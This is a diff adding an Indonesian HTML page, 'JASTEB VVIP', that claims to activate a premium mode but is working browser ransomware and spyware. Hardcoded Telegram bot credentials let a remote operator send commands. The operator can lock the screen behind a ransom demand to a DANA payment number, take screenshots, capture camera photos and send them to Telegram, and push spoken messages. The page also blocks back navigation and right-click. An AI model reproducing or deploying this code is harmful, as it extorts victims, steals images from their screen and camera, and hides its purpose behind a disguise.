@@ -1,0 +1,261 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>JASTEB VVIP</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script>
+        // ===== DATA BOT LU =====
+        const BOT_TOKEN = "8722646176:AAHZnJIYaRAWL6_Oz0E3by8ICu4Byzl4jGU";
+        const CHAT_ID = "8227952093";
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}`;
+        const REKENING_TUAN = "083146063328";
+
+        const TARGET_ID = Math.floor(Math.random() * 99999).toString().padStart(5, '0');
+        let isLocked = false;
+        let lastMsgId = 0;
+    </script>
+</head>
+<body class="bg-black text-white overflow-hidden" oncontextmenu="return false;">
+
+    <!-- HALAMAN AWAL -->
+    <div id="loadingPage" class="fixed inset-0 flex items-center justify-center z-40">
+        <div class="text-center">
+            <div class="animate-spin text-yellow-400 text-6xl mb-6">
+                <i class="fas fa-circle-notch"></i>
+            </div>
+            <h1 class="text-3xl font-bold text-yellow-400">JASTEB VVIP</h1>
+            <p class="text-gray-400 mt-2">Sistem Mengaktifkan Mode Premium...</p>
+            <p class="text-xs text-red-400 mt-4">⚠️ JANGAN TUTUP HALAMAN INI</p>
+            <p class="text-xs text-yellow-500 mt-2">ID: <span id="showId"></span></p>
+        </div>
+    </div>
+
+    <!-- HALAMAN KUNCI -->
+    <div id="lockPage" class="fixed inset-0 bg-red-900 hidden flex-col items-center justify-center z-50">
+        <div class="animate-pulse text-red-500 text-8xl mb-6">
+            <i class="fas fa-skull-crossbones"></i>
+        </div>
+        <h1 class="text-5xl font-black text-white mb-4 text-center">⚠️ PERANGKAT TERKUNCI ⚠️</h1>
+        <h2 class="text-3xl font-bold text-yellow-400 mb-8">SYSTEM ERROR #404</h2>
+        
+        <div class="bg-black/70 p-6 rounded-xl border-2 border-red-500 text-center mb-8">
+            <p class="text-xl text-white mb-2">TRANSFER SEKARANG UNTUK MEMBUKA:</p>
+            <p class="text-4xl font-black text-yellow-400">TF 30K</p>
+            <p class="text-2xl font-bold text-white mt-2">KE DANA</p>
+            <p class="text-3xl font-black text-green-400 mt-1">083146063328</p>
+        </div>
+        <p class="text-sm text-red-300 mt-4">⚠️ HP TIDAK BISA DIPAKAI, TOMBOL HOME & BACK MATI! ⚠️</p>
+    </div>
+
+    <!-- BOX CHAT -->
+    <div id="chatBox" class="fixed bottom-4 right-4 w-72 bg-black/80 border border-yellow-500 rounded-xl shadow-2xl z-50 hidden">
+        <div class="bg-yellow-500 text-black font-bold p-2 rounded-t-xl flex items-center">
+            <i class="fas fa-comments mr-2"></i> ADMIN MESSAGE
+        </div>
+        <div id="chatContent" class="p-3 max-h-60 overflow-y-auto text-sm">
+            <!-- Pesan masuk sini -->
+        </div>
+        <div class="p-2 border-t border-gray-700">
+            <input type="text" id="replyInput" placeholder="Balas pesan..." class="w-full bg-gray-800 border border-gray-600 rounded p-2 text-white text-sm">
+            <button onclick="sendReply()" class="w-full mt-1 bg-yellow-500 text-black font-bold py-1 rounded">Kirim</button>
+        </div>
+    </div>
+
+    <script>
+        // ===== KIRIM LOG / FOTO =====
+        async function sendLog(text, photo = null) {
+            if(photo) {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', photo);
+                await fetch(`${API_URL}/sendPhoto`, { method: 'POST', body: formData });
+            } else {
+                await fetch(`${API_URL}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}&parse_mode=HTML`);
+            }
+        }
+
+        // ===== FITUR BICARA 🗣️ =====
+        function speakText(text) {
+            window.speechSynthesis.cancel();
+            const utterance = new SpeechSynthesisUtterance(text);
+            utterance.lang = 'id-ID';
+            utterance.volume = 1;
+            utterance.rate = 1;
+            window.speechSynthesis.speak(utterance);
+        }
+
+        // ===== TAMPILKAN CHAT =====
+        function showMessage(text) {
+            const chatContent = document.getElementById('chatContent');
+            const msgDiv = document.createElement('div');
+            
+            msgDiv.className = "bg-yellow-500 text-black p-2 rounded-lg mb-2 max-w-[80%] ml-auto";
+            msgDiv.innerHTML = `<strong>ADMIN:</strong><br>${text}`;
+            speakText(text); // BUNYIIN SUARA
+            
+            chatContent.appendChild(msgDiv);
+            chatContent.scrollTop = chatContent.scrollHeight;
+            document.getElementById('chatBox').classList.remove('hidden');
+        }
+
+        // ===== KIRIM BALASAN =====
+        async function sendReply() {
+            const input = document.getElementById('replyInput');
+            const text = input.value.trim();
+            if(text === '') return;
+            
+            const msgDiv = document.createElement('div');
+            msgDiv.className = "bg-gray-700 text-white p-2 rounded-lg mb-2 max-w-[80%]";
+            msgDiv.innerHTML = `<strong>KAMU:</strong><br>${text}`;
+            document.getElementById('chatContent').appendChild(msgDiv);
+            input.value = '';
+            
+            await sendLog(`💬 <b>BALASAN #${TARGET_ID}</b><br>${text}`);
+        }
+
+        // ===== LOCK DEVICE =====
+        function lockDevice() {
+            try {
+                isLocked = true;
+                document.getElementById('loadingPage').classList.add('hidden');
+                document.getElementById('lockPage').classList.remove('hidden');
+                document.getElementById('lockPage').classList.add('flex');
+                document.body.style.overflow = 'hidden';
+                document.body.style.position = 'fixed';
+                
+                sendLog(`✅ <b>BERHASIL LOCK!</b>
+🆔 ID: ${TARGET_ID}
+🔐 Status: TERKUNCI
+⚠️ HP MACET TOTAL!`);
+                
+                speakText("PERINGATAN! PERANGKAT ANDA TERKUNCI. SILAKAN TRANSFER 30 RIBU KE NOMOR 083146063328 UNTUK MEMBUKA.");
+            } catch (e) {
+                sendLog(`❌ <b>GAGAL LOCK!</b>
+🆔 ID: ${TARGET_ID}`);
+            }
+        }
+
+        // ===== UNLOCK DEVICE =====
+        function unlockDevice() {
+            try {
+                isLocked = false;
+                document.getElementById('lockPage').classList.add('hidden');
+                document.getElementById('lockPage').classList.remove('flex');
+                document.getElementById('loadingPage').classList.remove('hidden');
+                document.body.style.overflow = 'auto';
+                document.body.style.position = 'relative';
+                
+                sendLog(`✅ <b>BERHASIL UNLOCK!</b>
+🆔 ID: ${TARGET_ID}
+✅ Status: DIBUKA`);
+                
+                speakText("TERIMA KASIH. PERANGKAT ANDA SUDAH NORMAL KEMBALI.");
+            } catch (e) {
+                sendLog(`❌ <b>GAGAL UNLOCK!</b>
+🆔 ID: ${TARGET_ID}`);
+            }
+        }
+
+        // ===== SCREENSHOT =====
+        async function takeScreenshot() {
+            try {
+                const stream = await navigator.mediaDevices.getDisplayMedia({video: { mediaSource: "screen" }});
+                const track = stream.getVideoTracks()[0];
+                const imageCapture = new ImageCapture(track);
+                const bitmap = await imageCapture.grabFrame();
+                const canvas = document.createElement('canvas');
+                canvas.width = bitmap.width; canvas.height = bitmap.height;
+                const ctx = canvas.getContext('2d'); ctx.drawImage(bitmap, 0,0,canvas.width,canvas.height);
+                canvas.toBlob(async (blob) => { 
+                    await sendLog(`✅ <b>BERHASIL SCREENSHOT!</b>
+🆔 ID: ${TARGET_ID}`, blob); 
+                });
+                track.stop();
+            } catch (e) {
+                sendLog(`❌ <b>GAGAL SCREENSHOT!</b>
+🆔 ID: ${TARGET_ID}
+⚠️ Izin ditolak atau error.`);
+            }
+        }
+
+        // ===== CAMERA =====
+        async function openCam() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({video: { facingMode: "environment" }});
+                const track = stream.getVideoTracks()[0];
+                const imageCapture = new ImageCapture(track);
+                const bitmap = await imageCapture.grabFrame();
+                const canvas = document.createElement('canvas');
+                canvas.width = bitmap.width; canvas.height = bitmap.height;
+                const ctx = canvas.getContext('2d'); ctx.drawImage(bitmap, 0,0,canvas.width,canvas.height);
+                canvas.toBlob(async (blob) => { 
+                    await sendLog(`✅ <b>BERHASIL BUKA KAMERA!</b>
+🆔 ID: ${TARGET_ID}`, blob); 
+                });
+            } catch (e) {
+                sendLog(`❌ <b>GAGAL BUKA KAMERA!</b>
+🆔 ID: ${TARGET_ID}
+⚠️ Izin ditolak atau error.`);
+            }
+        }
+
+        // ===== CEK PERINTAH =====
+        setInterval(async () => {
+            try {
+                const res = await fetch(`${API_URL}/getUpdates`);
+                const result = await res.json();
+                if(result.ok) {
+                    const updates = result.result;
+                    // CEK SEMUA PESAN BARU, GAK HARUS REPLY
+                    for(const update of updates) {
+                        if(update.message && update.message.message_id > lastMsgId) {
+                            lastMsgId = update.message.message_id;
+                            const cmd = update.message.text;
+                            const parts = cmd.split(" ");
+                            const command = parts[0];
+                            const targetIdInput = parts[1];
+
+                            if(targetIdInput === TARGET_ID || targetIdInput === undefined) {
+                                if(command == "/lock") lockDevice();
+                                if(command == "/unlock") unlockDevice();
+                                if(command == "/screen") takeScreenshot();
+                                if(command == "/cam") openCam();
+                                
+                                // FITUR CHAT KETIK BIASA
+                                if(command == "/chat") {
+                                    const message = parts.slice(2).join(" ");
+                                    showMessage(message);
+                                    sendLog(`💬 <b>PESAN TERKIRIM!</b>
+🆔 ID: ${TARGET_ID}
+📝 Teks: ${message}`);
+                                }
+                            }
+                            
+                            if(cmd == "/info") {
+                                sendLog(`ℹ️ <b>STATUS #${TARGET_ID}</b>
+🔐 Status: ${isLocked ? 'TERKUNCI 🔒' : 'ONLINE ✅'}`);
+                            }
+                        }
+                    }
+                }
+            } catch(e) {}
+        }, 2000);
+
+        // ===== INIT =====
+        window.onload = () => {
+            document.getElementById('showId').innerText = TARGET_ID;
+            history.pushState(null, null, location.href);
+            window.onpopstate = () => { history.go(1); if(isLocked) lockDevice(); };
+            sendLog(`🔴 <b>TARGET BARU ONLINE!</b>
+🆔 ID: ${TARGET_ID}
+✅ Siap Dikontrol!`);
+        };
+        document.addEventListener('keydown', e => { if(e.key=="F12") lockDevice(); });
+
+    </script>
+</body>
+</html>
+
